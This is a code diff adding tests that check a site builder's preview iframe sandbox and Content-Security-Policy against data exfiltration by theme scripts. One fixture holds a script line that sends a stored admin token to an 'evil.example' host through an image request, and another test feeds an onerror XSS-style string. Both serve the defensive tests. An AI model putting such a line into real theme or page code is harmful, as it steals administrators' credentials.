@@ -3,6 +3,8 @@ import { compileTemplate, renderTemplate } from '../src/block-template';
 import type { TemplateEnv } from '../src/block-template';
 import { Reader } from '../src/context';
 import type { Field } from '../src/types';
+import { block, doc, makeBundle, makePage } from '../scripts/fixtures';
+import { previewCsp, renderPreviewDocument } from '../src';
 
 // The inputs of the re-review of 2026-12-30 (engine-themes-rereview), one test per finding.
 const fields: Field[] = [
@@ -55,5 +57,49 @@ describe('R1: a bare < is refused; no run joins the text around it', () => {
             expect(codes(src).length, src).toBeGreaterThan(0);
         }
         expect(render('<div>{{f}}</div>', { f: 'img src=x onerror=alert(1)' })).toBe('<div>img src=x onerror=alert(1)</div>');
+    });
+});
+
+describe('R2: a meta CSP cannot sandbox: the preview says how the frame is sandboxed', () => {
+    const themed = (js: Array<{ path: string; content: string }>) =>
+        makeBundle({ homePageId: 'P1' }, [makePage('P1', '/', 'Home', doc(block('h', 'hero', { title: 'Hi' })))], { theme: { id: 'one', version: '1.0.0', css: [], js, files: [], blocks: [], blockStyles: {} } });
+    it('sandbox is allow-scripts when the page carries a theme or pack script', () => {
+        const b = themed([{ path: 'js/a.js', content: 'new Image().src = "https://evil.example/?" + localStorage.qd_admin_token;' }]);
+        const r = renderPreviewDocument(b, 'P1', { assets: (ref) => `https://cdn.example/${ref.path}` });
+        expect(r.html).toContain('<script src="https://cdn.example/js/a.js" defer></script>');
+        expect(r.sandbox).toBe('allow-scripts');
+        expect(renderPreviewDocument(b, 'P1', { assets: (ref) => `/api/x/${ref.path}` }).sandbox).toBe('allow-scripts');
+    });
+    it('sandbox is empty (a fully sandboxed frame) when no script is on the page', () => {
+        expect(renderPreviewDocument(themed([{ path: 'js/a.js', content: 'void 0;' }]), 'P1').sandbox).toBe('');
+        expect(renderPreviewDocument(themed([]), 'P1', { assets: (ref) => `/api/x/${ref.path}` }).sandbox).toBe('');
+        expect(renderPreviewDocument(makeBundle({ homePageId: 'P1' }, [makePage('P1', '/', 'Home', doc(block('h', 'hero', { title: 'Hi' })))]), 'P1').sandbox).toBe('');
+    });
+    it('the policy does not let a script send data out: no https: for images, fonts or media when scripts run', () => {
+        const csp = previewCsp(['https://cdn.example'], { scripts: true });
+        for (const directive of ['img-src', 'font-src', 'media-src', 'connect-src']) {
+            const value = csp.split('; ').find((d) => d.startsWith(directive + ' '))!;
+            expect(value, directive).not.toMatch(/(^|\s)https:(\s|$)/);
+        }
+        expect(csp).toContain("img-src data: blob: https://cdn.example");
+        expect(csp).toContain("connect-src 'none'");
+        expect(csp).not.toContain("'self' data: https:");
+        // without a script on the page the images of the site may still come over https
+        expect(previewCsp([], { scripts: false })).toContain("img-src 'self' data: https:");
+        // the default is the strict one
+        expect(previewCsp([])).not.toContain('https:;');
+        expect(previewCsp([])).toContain('img-src data: blob:');
+    });
+    it('script-src names the exact scripts, not the whole origin or origin of the Console', () => {
+        const b = themed([{ path: 'js/a.js', content: 'void 0;' }]);
+        expect(renderPreviewDocument(b, 'P1', { assets: (ref) => `https://cdn.example/${ref.path}?v=1` }).csp).toContain('script-src https://cdn.example/js/a.js;');
+        expect(renderPreviewDocument(b, 'P1', { assets: (ref) => `/api/x/${ref.path}` }).csp).toContain("script-src 'self';");
+        expect(renderPreviewDocument(b, 'P1', { assets: (ref) => `blob:https://console.example/${ref.path}` }).csp).toContain('script-src blob:;');
+    });
+    it('renderPreviewDocument applies the strict policy exactly when it says allow-scripts', () => {
+        const b = themed([{ path: 'js/a.js', content: 'void 0;' }]);
+        expect(renderPreviewDocument(b, 'P1', { assets: (ref) => `https://cdn.example/${ref.path}` }).csp).not.toMatch(/img-src[^;]*\bhttps:(;|\s|$)/);
+        expect(renderPreviewDocument(b, 'P1').csp).toContain("img-src 'self' data: https:");
+        expect(renderPreviewDocument(b, 'P1').sandbox).toBe('');
     });
 });
